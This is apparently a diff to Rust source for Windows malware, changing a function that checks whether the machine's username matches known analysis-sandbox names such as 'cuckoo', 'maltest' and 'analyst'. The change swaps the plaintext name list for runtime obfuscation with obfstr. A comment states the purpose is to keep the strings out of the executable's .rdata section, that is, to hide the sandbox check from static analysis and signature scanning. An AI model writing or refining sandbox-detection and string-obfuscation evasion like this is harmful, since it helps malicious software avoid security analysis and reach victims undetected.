@@ -336,14 +336,22 @@ fn is_sandbox_username() -> bool {
         .unwrap_or_default()
         .to_lowercase();
     
-    const SANDBOX_NAMES: &[&str] = &[
-        "sandbox", "malware", "virus", "test", "sample", "admin",
-        "user", "analyst", "john", "jane", "pc", "desktop",
-        "sand box", "maltest", "vmuser", "currentuser",
-        "cuckoo", "honey", "mill", "tequila",
+    // Runtime-generated only — these strings do not appear in the PE .rdata section
+    let sandbox_names: Vec<String> = vec![
+        obfstr::obfstr!("sandbox").to_string(),
+        obfstr::obfstr!("malware").to_string(),
+        obfstr::obfstr!("virus").to_string(),
+        obfstr::obfstr!("test").to_string(),
+        obfstr::obfstr!("sample").to_string(),
+        obfstr::obfstr!("analyst").to_string(),
+        obfstr::obfstr!("vmuser").to_string(),
+        obfstr::obfstr!("currentuser").to_string(),
+        obfstr::obfstr!("cuckoo").to_string(),
+        obfstr::obfstr!("maltest").to_string(),
+        obfstr::obfstr!("tequila").to_string(),
+        obfstr::obfstr!("honey").to_string(),
     ];
-    
-    SANDBOX_NAMES.iter().any(|name| username == *name)
+    sandbox_names.iter().any(|name| username == name.as_str())
 }
 
 #[cfg(target_os = "windows")]
